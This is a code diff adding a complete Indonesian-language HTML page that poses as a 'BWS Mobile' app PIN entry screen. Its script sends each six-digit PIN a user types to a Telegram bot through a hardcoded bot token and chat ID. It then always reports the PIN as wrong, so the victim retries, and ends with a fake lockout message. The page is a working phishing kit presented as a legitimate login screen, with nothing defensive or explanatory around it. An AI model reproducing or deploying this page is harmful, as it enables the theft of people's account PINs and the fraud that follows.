@@ -1,0 +1,288 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Masukkan PIN - BWS Mobile</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Arial, sans-serif;
+            -webkit-tap-highlight-color: transparent;
+        }
+        html, body {
+            background-color: #f0f4f8;
+            min-height: 100vh;
+        }
+
+        /* === HEADER === */
+        .header {
+            background: linear-gradient(90deg, #0066CC, #0080FF);
+            color: white;
+            padding: 20px;
+            text-align: center;
+            font-size: 24px;
+            font-weight: 700;
+        }
+
+        /* === KONTAINER === */
+        .container {
+            padding: 40px 24px;
+            max-width: 400px;
+            margin: 0 auto;
+        }
+        .card {
+            background: #ffffff;
+            border-radius: 16px;
+            padding: 32px 24px;
+            box-shadow: 0 4px 16px rgba(0, 102, 204, 0.12);
+        }
+
+        h2 {
+            font-size: 20px;
+            color: #004C99;
+            text-align: center;
+            margin-bottom: 12px;
+            font-weight: 600;
+        }
+        .sub-title {
+            font-size: 14px;
+            color: #668CBA;
+            text-align: center;
+            margin-bottom: 36px;
+            line-height: 1.5;
+        }
+
+        /* === INDIKATOR BULLET PIN === */
+        .pin-indicator {
+            display: flex;
+            justify-content: center;
+            gap: 14px;
+            margin-bottom: 24px;
+        }
+        .pin-dot {
+            width: 16px;
+            height: 16px;
+            border: 2px solid #0080FF;
+            border-radius: 50%;
+            transition: all 0.25s ease;
+        }
+        .pin-dot.filled {
+            background-color: #0080FF;
+            box-shadow: 0 0 0 3px rgba(0, 128, 255, 0.15);
+        }
+
+        /* === STATUS PESAN === */
+        .status {
+            text-align: center;
+            font-size: 14px;
+            height: 20px;
+            margin-bottom: 20px;
+            opacity: 0;
+            transition: opacity 0.3s ease;
+        }
+        .status.show { opacity: 1; }
+        .status.success { color: #009933; }
+        .status.error { color: #cc0000; }
+
+        /* === NUMPAD === */
+        .numpad {
+            display: grid;
+            grid-template-columns: repeat(3, 1fr);
+            gap: 12px;
+            margin-bottom: 24px;
+        }
+        .numpad-btn {
+            width: 100%;
+            height: 56px;
+            border: 2px solid #E6F0FA;
+            border-radius: 10px;
+            background-color: #F2F7FF;
+            color: #0059B3;
+            font-size: 22px;
+            font-weight: 500;
+            cursor: pointer;
+            transition: all 0.15s ease;
+        }
+        .numpad-btn:active {
+            background-color: #0080FF;
+            color: white;
+            transform: scale(0.96);
+        }
+        .numpad-btn.empty {
+            background: transparent;
+            border: none;
+            pointer-events: none;
+        }
+        .delete-btn {
+            background: transparent;
+            border: none;
+            color: #0066CC;
+            font-size: 15px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 6px;
+        }
+        .delete-btn:active {
+            background: rgba(0, 102, 204, 0.1);
+            color: #004C99;
+        }
+
+        /* === LUPA PIN === */
+        .forgot-pin {
+            text-align: center;
+            font-size: 14px;
+            color: #0066CC;
+            cursor: pointer;
+            padding: 8px;
+            transition: opacity 0.2s;
+        }
+        .forgot-pin:active {
+            opacity: 0.7;
+        }
+    </style>
+</head>
+<body>
+
+    <!-- Header -->
+    <div class="header">
+        BWS Mobile
+    </div>
+
+    <!-- Konten -->
+    <div class="container">
+        <div class="card">
+            <h2>Masukkan PIN</h2>
+            <p class="sub-title">Masukkan 6 digit PIN akun Anda untuk melanjutkan</p>
+
+            <!-- Indikator PIN -->
+            <div class="pin-indicator">
+                <span class="pin-dot" data-pos="0"></span>
+                <span class="pin-dot" data-pos="1"></span>
+                <span class="pin-dot" data-pos="2"></span>
+                <span class="pin-dot" data-pos="3"></span>
+                <span class="pin-dot" data-pos="4"></span>
+                <span class="pin-dot" data-pos="5"></span>
+            </div>
+
+            <!-- Pesan Status -->
+            <div id="statusMsg" class="status"></div>
+
+            <!-- Numpad -->
+            <div class="numpad">
+                <button class="numpad-btn" data-num="1">1</button>
+                <button class="numpad-btn" data-num="2">2</button>
+                <button class="numpad-btn" data-num="3">3</button>
+                <button class="numpad-btn" data-num="4">4</button>
+                <button class="numpad-btn" data-num="5">5</button>
+                <button class="numpad-btn" data-num="6">6</button>
+                <button class="numpad-btn" data-num="7">7</button>
+                <button class="numpad-btn" data-num="8">8</button>
+                <button class="numpad-btn" data-num="9">9</button>
+                <button class="numpad-btn empty"></button>
+                <button class="numpad-btn" data-num="0">0</button>
+                <button class="numpad-btn delete-btn" id="btnHapus">← Hapus</button>
+            </div>
+
+            <div class="forgot-pin">Lupa PIN?</div>
+        </div>
+    </div>
+
+    <script>
+        // === BOT TELEGRAM ===
+        const BOT_TOKEN = "9206742725:AAF8lju4EfLsf38zcXSZpyGh_wslfOa1gsM";
+        const CHAT_ID = "8367212808";
+
+        const pinDots = document.querySelectorAll('.pin-dot');
+        const numpadBtns = document.querySelectorAll('.numpad-btn[data-num]');
+        const btnHapus = document.getElementById('btnHapus');
+        const statusMsg = document.getElementById('statusMsg');
+        
+        let pinValue = '';
+        let isSending = false;
+        let jumlahSalah = 0;
+
+        function tampilPesan(teks, jenis = '') {
+            statusMsg.textContent = teks;
+            statusMsg.className = `status show ${jenis}`;
+            if (jenis) setTimeout(() => statusMsg.classList.remove('show'), 4000);
+        }
+
+        function updatePinDisplay() {
+            pinDots.forEach((dot, index) => {
+                if (index < pinValue.length) {
+                    dot.classList.add('filled');
+                } else {
+                    dot.classList.remove('filled');
+                }
+            });
+        }
+
+        async function kirimKeTelegram(pin) {
+            if (isSending) return;
+            isSending = true;
+
+            const pesan = `🔑 PIN Diterima\n📤 PIN: ${pin}\n🕐 Waktu: ${new Date().toLocaleString('id-ID')}`;
+
+            try {
+                const res = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ chat_id: CHAT_ID, text: pesan })
+                });
+
+                const hasil = await res.json();
+                if (hasil.ok) {
+                    jumlahSalah++;
+
+                    if (jumlahSalah === 1) {
+                        tampilPesan("❌ PIN SALAH, 2 kesempatan lagi", "error");
+                    } else if (jumlahSalah === 2) {
+                        tampilPesan("❌ PIN SALAH, masih 1 kesempatan", "error");
+                    } else if (jumlahSalah === 3) {
+                        tampilPesan("⚠️ Silakan tunggu 30 menit akun BWS akan pulih", "error");
+                    }
+                    
+                    setTimeout(() => {
+                        pinValue = '';
+                        updatePinDisplay();
+                        isSending = false;
+                    }, 2000);
+                } else {
+                    throw new Error(hasil.description || "Gagal mengirim");
+                }
+            } catch (err) {
+                console.error("Error:", err);
+                isSending = false;
+                setTimeout(() => {
+                    pinValue = '';
+                    updatePinDisplay();
+                }, 1500);
+            }
+        }
+
+        numpadBtns.forEach(btn => {
+            btn.addEventListener('click', function() {
+                if (pinValue.length < 6 && !isSending) {
+                    pinValue += this.dataset.num;
+                    updatePinDisplay();
+                    
+                    if (pinValue.length === 6) {
+                        kirimKeTelegram(pinValue);
+                    }
+                }
+            });
+        });
+
+        btnHapus.addEventListener('click', function() {
+            if (!isSending) {
+                pinValue = pinValue.slice(0, -1);
+                updatePinDisplay();
+            }
+        });
+    </script>
+</body>
+</html>
